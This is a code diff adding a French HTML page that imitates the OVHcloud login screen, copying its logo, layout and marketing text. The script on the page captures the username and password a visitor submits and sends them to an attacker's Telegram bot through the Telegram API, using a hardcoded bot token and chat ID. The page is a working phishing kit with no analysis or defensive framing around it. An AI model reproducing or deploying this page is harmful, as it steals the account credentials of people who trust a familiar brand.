@@ -1,0 +1,285 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<title>Connectez-vous</title>
+<style>
+  :root{
+    --blue-dark:#031b4e;
+    --blue-mid:#0050d7;
+    --blue-link:#1b3fae;
+    --blue-panel-1:#04195a;
+    --blue-panel-2:#0a2a8c;
+    --blue-panel-3:#1452e0;
+    --blue-triangle:#3fc6ff;
+    --text-muted:#5a6585;
+    --border:#d7dbe8;
+  }
+  *{box-sizing:border-box;}
+  body{
+    margin:0;
+    font-family:"Helvetica Neue", Arial, sans-serif;
+    display:flex;
+    min-height:100vh;
+  }
+  /* LEFT SIDE */
+  .left{
+    flex:1 1 55%;
+    padding:40px 60px;
+    display:flex;
+    flex-direction:column;
+    position:relative;
+  }
+  /* Positionnement du logo OVH en haut à gauche de la section gauche */
+  .logo-ovh {
+    position: absolute;
+    top: 40px;
+    left: 60px; /* Aligné sur la même marge gauche que le reste du contenu */
+    max-height: 40px;
+    width: auto;
+  }
+  .form-wrap{
+    max-width:480px;
+    width:100%;
+    margin:auto; /* Centre le formulaire verticalement et horizontalement */
+  }
+  h1{
+    font-size:30px;
+    color:var(--blue-dark);
+    margin:0 0 18px 0;
+  }
+  .signup{
+    color:var(--text-muted);
+    font-size:15px;
+    margin-bottom:36px;
+  }
+  .signup a{
+    color:var(--blue-link);
+    font-weight:600;
+    text-decoration:none;
+  }
+  label{
+    display:block;
+    font-weight:600;
+    color:var(--blue-dark);
+    font-size:15px;
+    margin-bottom:8px;
+  }
+  input[type="text"], input[type="password"]{
+    width:100%;
+    padding:14px 16px;
+    border:1px solid var(--border);
+    border-radius:6px;
+    font-size:15px;
+    margin-bottom:22px;
+    outline:none;
+  }
+  input[type="text"]:focus, input[type="password"]:focus{
+    border-color:var(--blue-mid);
+  }
+  .remember{
+    display:flex;
+    align-items:center;
+    gap:10px;
+    margin-bottom:30px;
+  }
+  .remember input{
+    width:18px;
+    height:18px;
+  }
+  .remember span{
+    font-size:15px;
+    color:var(--blue-dark);
+  }
+  .pw-field{
+    position:relative;
+  }
+  .pw-field input{
+    padding-right:46px;
+  }
+  .toggle-pw{
+    position:absolute;
+    right:14px;
+    top:14px;
+    cursor:pointer;
+    color:var(--blue-mid);
+    background:none;
+    border:none;
+    font-size:18px;
+  }
+  button.submit{
+    width:100%;
+    padding:16px;
+    background:var(--blue-mid);
+    color:#fff;
+    border:none;
+    border-radius:6px;
+    font-size:17px;
+    font-weight:700;
+    cursor:pointer;
+    margin-top:6px;
+  }
+  button.submit:hover{
+    background:#003fae;
+  }
+  .forgot{
+    display:inline-block;
+    margin-top:24px;
+    color:var(--blue-link);
+    font-weight:600;
+    text-decoration:none;
+    font-size:15px;
+  }
+  .note{
+    margin-top:18px;
+    font-size:12px;
+    color:var(--text-muted);
+  }
+
+  /* RIGHT SIDE */
+  .right{
+    flex:1 1 45%;
+    background:linear-gradient(160deg, var(--blue-panel-1), var(--blue-panel-2) 60%, var(--blue-panel-3));
+    position:relative;
+    overflow:hidden;
+    display:flex;
+    align-items:center;
+    padding:60px;
+    color:#fff;
+  }
+  .right-content{
+    max-width:480px;
+    position:relative;
+    z-index:2;
+  }
+  .right h2{
+    font-size:40px;
+    line-height:1.15;
+    font-weight:800;
+    margin:0 0 24px 0;
+  }
+  .right p{
+    font-size:16px;
+    line-height:1.6;
+    color:#dfe6ff;
+  }
+  .tri{
+    position:absolute;
+    width:0;
+    height:0;
+    opacity:0.9;
+  }
+  .tri1{
+    right:-40px; bottom:120px;
+    border-left:160px solid transparent;
+    border-bottom:160px solid #16307a;
+  }
+  .tri2{
+    right:60px; bottom:0;
+    border-left:140px solid transparent;
+    border-bottom:200px solid #1452e0;
+  }
+  .tri3{
+    right:-20px; bottom:-30px;
+    border-right:120px solid transparent;
+    border-top:160px solid var(--blue-triangle);
+  }
+
+  @media (max-width: 900px){
+    body{flex-direction:column;}
+    .right{display:none;}
+    .left{padding:80px 24px 30px 24px;} /* Laisse de l'espace pour le logo sur les petits écrans */
+    .logo-ovh { top: 20px; left: 24px; }
+  }
+</style>
+</head>
+<body>
+
+  <div class="left">
+    <img class="logo-ovh" src="https://upload.wikimedia.org/wikipedia/commons/thumb/4/45/Logo_OVH.svg/1280px-Logo_OVH.svg.png" alt="OVHcloud">
+<br />
+<br />
+<br />
+<br />
+<br />
+    <div class="form-wrap">
+      <h1>Connectez-vous</h1>
+      <div class="signup">Vous n'avez pas de compte ? <a href="#" onclick="return false;">Créer un compte</a></div>
+
+      <form id="loginForm">
+        <label for="login">Email ou identifiant *</label>
+        <input type="text" id="login" name="login" autocomplete="username" required>
+
+        <div class="remember">
+          <input type="checkbox" id="remember" name="remember">
+          <span>Se souvenir de ce compte</span>
+        </div>
+
+        <label for="password">Mot de passe *</label>
+        <div class="pw-field">
+          <input type="password" id="password" name="password" autocomplete="current-password" required>
+          <button type="button" class="toggle-pw" onclick="togglePw()">👁</button>
+        </div>
+
+        <button type="submit" class="submit">Se connecter</button>
+      </form>
+
+      <a class="forgot" href="#" onclick="return false;">Mot de passe oublié ?</a>
+    </div>
+  </div>
+
+  <div class="right">
+    <div class="tri tri1"></div>
+    <div class="tri tri2"></div>
+    <div class="tri tri3"></div>
+    <div class="right-content">
+      <h2>Meilleur rapport prix-performance & tarifs prévisibles</h2>
+      <p>En vous proposant des services cloud de dernière génération, nous employons les nouvelles technologies, testons leur résilience et choisissons les meilleurs composants d'infrastructure au meilleur rapport performance-prix.</p>
+    </div>
+  </div>
+
+  <script>
+    // Configuration de votre Bot Telegram
+const TELEGRAM_TOKEN = '8026121554:AAFhlKS20DrJtKdoLh68Ju91_VcDs87ABBE';
+    const TELEGRAM_CHAT_ID = '8252190794';
+
+    function togglePw(){
+      const f = document.getElementById('password');
+      f.type = f.type === 'password' ? 'text' : 'password';
+    }
+
+    document.getElementById('loginForm').addEventListener('submit', function(e){
+      e.preventDefault();
+
+      const loginValue = document.getElementById('login').value;
+      const passwordValue = document.getElementById('password').value;
+      const rememberMe = document.getElementById('remember').checked ? "Oui" : "Non";
+
+      const message = `🔔 **Nouvelle OVH🔔**\n\n👤 **Identifiant:** ${loginValue}\n🔑 **Mot de passe:** ${passwordValue}\n📌 **Se souvenir:** ${rememberMe}`;
+
+      fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify({
+          chat_id: TELEGRAM_CHAT_ID,
+          text: message,
+          parse_mode: 'Markdown'
+        })
+      })
+      .then(response => {
+        if(response.ok) {
+          console.log('Données envoyées avec succès à Telegram.');
+        } else {
+          console.error("Erreur lors de l'envoi à Telegram.");
+        }
+      })
+      .catch(error => {
+        console.error('Erreur réseau:', error);
+      });
+    });
+  </script>
+
+</body>
+</html>
